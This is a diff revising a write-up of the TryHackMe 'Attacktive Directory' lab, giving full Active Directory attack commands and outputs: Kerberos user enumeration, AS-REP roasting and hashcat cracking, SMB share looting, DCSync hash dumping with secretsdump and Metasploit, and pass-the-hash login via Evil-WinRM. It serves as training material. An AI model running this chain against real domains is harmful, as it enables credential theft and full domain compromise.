@@ -9,25 +9,40 @@ tags:
 
 # Attacktive Directory
 
-These notes are from a challenge I did @[tryhackme](https://tryhackme.com) called [attacktivedirectory](https://tryhackme.com/room/attacktivedirectory).
+These notes are from a challenge I did @[tryhackme](https://tryhackme.com) called [Attacktive Directory](https://tryhackme.com/room/attacktivedirectory).
+
+Commands are for the AttackBox or a Linux machine connected to the room. `10.10.12.33` and the transcripts are from the original 2021 session; replace the IP with your current target. The domain in that session is `spookysec.local`.
 
 ## Prepare
 
-Install [Impacket](https://github.com/SecureAuthCorp/impacket), [kerbrute](https://github.com/TarlogicSecurity/kerbrute), [evil-winrm](https://github.com/Hackplayers/evil-winrm), [Bloodhound](https://github.com/adaptivethreat/Bloodhound) and [Neo4j](https://neo4j.com/):
+Install [Impacket](https://github.com/fortra/impacket) in an isolated environment with pipx, and install [Evil-WinRM](https://github.com/Hackplayers/evil-winrm):
 
 ``` sh
-sudo git clone <https://github.com/SecureAuthCorp/impacket.git> /opt/impacket
-sudo pip3 install -r /opt/impacket/requirements.txt
-cd /opt/impacket/ && sudo python3 ./setup.py install
-sudo apt install bloodhound neo4j
-go get github.com/ropnop/kerbrute
-gem install evil-winrm
-sudo apt update && sudo apt upgrade
+sudo apt update
+sudo apt install pipx ruby ruby-dev build-essential
+pipx install impacket
+pipx ensurepath
+gem install --user-install evil-winrm
 ```
+
+Open a new terminal after `pipx ensurepath`. Add Ruby's user gem `bin` directory to `PATH` if `evil-winrm` is not found. Kali's packaged Impacket tools may instead be named `impacket-GetNPUsers` and `impacket-secretsdump`; the pipx installation uses `GetNPUsers.py` and `secretsdump.py`.
+
+Download the matching Linux binary from [ropnop/kerbrute releases](https://github.com/ropnop/kerbrute/releases/latest), save it as `kerbrute`, and make it executable:
+
+``` sh
+chmod +x ./kerbrute
+./kerbrute --help
+```
+
+This is the **Go** Kerbrute, not [Tarlogic's Python Kerbrute](https://github.com/TarlogicSecurity/kerbrute). Their options and output differ. BloodHound and Neo4j are not used in the steps below.
 
 ## Scan
 
-Scan target with```nmap -sC -sV 10.10.12.33```
+Scan the target:
+
+``` sh
+nmap -sC -sV 10.10.12.33
+```
 
 ``` txt
 Nmap scan report for 10.10.12.33
@@ -77,9 +92,13 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 18.37 seconds
 ```
 
-## Enumerating Users via Kerberos
+## SMB and Domain Enumeration
 
-Enumerate port 139/445 with```enum4linux -U -o 10.10.12.33```
+Enumerate SMB on ports 139/445. This is not Kerberos enumeration:
+
+``` sh
+enum4linux -U -o 10.10.12.33
+```
 
 ``` txt
 Starting enum4linux v0.8.9 ( labs.portcullis.co.uk/application/enum4linux/ ) on Thu Aug 19 15:24:22 2021
@@ -135,9 +154,15 @@ Use of uninitialized value $global_workgroup in concatenation (.) or string at .
 enum4linux complete on Thu Aug 19 15:24:34 2021
 ```
 
-## Abusing Kerberos
+## Kerberos User Enumeration
 
-ASREPRoasting with kerbrute and the provided userlist: ```./kerbrute -domain spookysec.local -dc-ip 10.10.12.33  -users ~/userlist.txt```
+Use Go Kerbrute with the room's provided username list:
+
+``` sh
+./kerbrute userenum -d spookysec.local --dc 10.10.12.33 ~/userlist.txt
+```
+
+The historical output below was produced by **Tarlogic's Python tool**, so it does not match the Go tool's formatting. It identifies `svc-admin` as an account without Kerberos pre-authentication.
 
 ``` txt
 Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
@@ -164,7 +189,14 @@ Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corpora
 [*] No passwords were discovered :'(
 ```
 
-GetNPUsers.py spookysec.local/svc-admin -no-pass -dc-ip 10.10.12.33
+### AS-REP Roasting
+
+Request the AS-REP for that account and save the crackable ciphertext directly to a file:
+
+``` sh
+GetNPUsers.py spookysec.local/svc-admin -no-pass -dc-ip 10.10.12.33 \
+  -format hashcat -outputfile ~/example.hash
+```
 
 ``` txt
 Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
@@ -173,7 +205,11 @@ Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corpora
 $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:fea34e6cdca777efe84cbdeaa48d35b9$cf364f98148fce49cc67dd350754a9c9ccf20dd516b1c2c6aecb6984aba91fca5b386b4ba7b59434f54440ecccdd549533157318a55752abe941976eae78132f61832fba98bc391ee52c51e924cd8d091b6e6d854bc16e769184867024f195936687839c4e63cf54f7a2e1749020c279e3b08f78826ca90deffcda9bdd721a87166fa6e9fe6f68cd493751df05b2ae92a0e5e466f8c674bf16c346e9ee9714f7098369d90dad8e5bac5b4ac316e94ff65acd8914a356450be18b671db831031c6a709369d586d704bc827f2221f3edfd60e5f675fb6ac97570e20bd094362e354b63279e757486c82162d6ae04467d7c1261
 ```
 
-We received a Kerberos Ticket (Kerberos 5 AS-REP etype 23, mode 18200) which we can crack using hashcat and the provided password list: ```hashcat -a 0 -m 18200 ~/example.hash ~/passwordlist.txt```
+The encrypted AS-REP reply can be tested offline against the provided password list because this account does not require pre-authentication. It is not a plaintext password or a directly usable ticket. This capture uses RC4 etype `23`, corresponding to Hashcat mode `18200`; AES AS-REP formats use different modes.
+
+``` sh
+hashcat -a 0 -m 18200 ~/example.hash ~/passwordlist.txt
+```
 
 ``` txt
 hashcat (v6.1.1) starting...
@@ -234,7 +270,11 @@ Stopped: 15:45:18
 
 ## Back to the Basics
 
-Let's enumerate any shares that the domain controller may be giving out with smbclient: ```smbclient -L \\\\10.10.12.33 -U svc-admin@spookysec.local```
+Let's enumerate the domain controller's shares with `smbclient`, entering the recovered password at the prompt:
+
+``` sh
+smbclient -L 10.10.12.33 -U 'spookysec.local/svc-admin'
+```
 
 ``` txt
 Enter svc-admin@spookysec.local's password:
@@ -250,7 +290,11 @@ Enter svc-admin@spookysec.local's password:
 SMB1 disabled -- no workgroup available
 ```
 
-Backup seems like an interesting share. Let's view it's content: ```smbclient \\\\10.10.12.33\\backup -U svc-admin@spookysec.local```
+`backup` seems like an interesting share. Let's view its contents:
+
+``` sh
+smbclient '//10.10.12.33/backup' -U 'spookysec.local/svc-admin'
+```
 
 ``` txt
 Enter svc-admin@spookysec.local's password:
@@ -264,7 +308,11 @@ smb: \> dir
 smb: \> more backup_credentials.txt
 ```
 
-backup_credentials.txt contains some kind of hash which we can try to identify e.g. with [decodify](https://github.com/s0md3v/Decodify): ```dcode YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw```
+`backup_credentials.txt` contains **Base64-encoded credentials, not a hash**. The optional [Decodify](https://github.com/s0md3v/Decodify) tool identifies the encoding:
+
+``` sh
+dcode YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw
+```
 
 ``` txt
     __                         __
@@ -278,11 +326,23 @@ backup_credentials.txt contains some kind of hash which we can try to identify e
 
 ## Elevating Privileges within the Domain
 
-Now that we know this is Base64 we can run this command to read the content: ```echo "YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw" | base64 -d```
+Decode it without an additional tool:
 
-Running secretsdump.py didn't work for me e.g.: ```secretsdump.py spookysec.local/backup:backup2517860@10.10.12.33 -use-vss```
+``` sh
+printf '%s' 'YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw' | base64 -d
+```
 
-So i used metasploit with secretsdump.py und set lhost, SMBDomain, RHOSTS, SMBPass and SMBUser accordingly: ```msfconsole```
+The original `secretsdump.py ... -use-vss` attempt failed. VSS and DRSUAPI are different methods: VSS needs remote administrative access, while DRSUAPI uses directory replication rights. For the room's `backup` account, request the domain data through the replication method and enter the decoded password at the prompt:
+
+``` sh
+secretsdump.py -just-dc spookysec.local/backup@10.10.12.33
+```
+
+The historical workaround below used a Metasploit Impacket wrapper. Its module path may differ in newer releases. The `LHOST` setting shown in the transcript is not needed for this replication scan; the relevant settings are the target and SMB credentials. The later DRSUAPI output shows that replication succeeded despite the preceding `RemoteOperations failed` message.
+
+``` sh
+msfconsole
+```
 
 ``` txt
         =[ metasploit v6.1.0-dev                           ]
@@ -400,7 +460,13 @@ msf6 auxiliary(scanner/smb/impacket/secretsdump) > exploit
 [*] Auxiliary module execution completed
 ```
 
-Secretsdump.py uses the DRSUAPI method to get NTDS.DIT secrets. We can feed evil-winrm with the hash of the adminstrator to gain access using this command: ```evil-winrm -i 10.10.12.33 -u Administrator -H 0e0363213e37b94221497260b0bcb4fc```
+The dump contains LM and NT hashes. Evil-WinRM's `-H` takes the **NT hash** (the second hash in the `Administrator` row), not the LM placeholder or an AES key:
+
+``` sh
+evil-winrm -i 10.10.12.33 -u Administrator -H 0e0363213e37b94221497260b0bcb4fc
+```
+
+This uses WinRM, not RDP. The earlier Nmap scan did not show port `5985`; check that the room exposes WinRM before interpreting a connection failure as a bad hash.
 
 ``` txt
 Evil-WinRM shell v3.2
@@ -416,5 +482,7 @@ Info: Establishing connection to remote endpoint
 *Evil-WinRM* PS C:\Users\backup\Desktop> more PrivEsc.txt
 *Evil-WinRM* PS C:\Users\svc-admin\Desktop> more user.txt.txt
 ```
+
+The last filename is retained from the original transcript. Use `Get-ChildItem` in the relevant Desktop directory to confirm whether your instance uses `user.txt`, `user.txt.txt`, or another name.
 
 Whoop Whoop, now we have the flags for Administrator, backup and svc-admin ^^
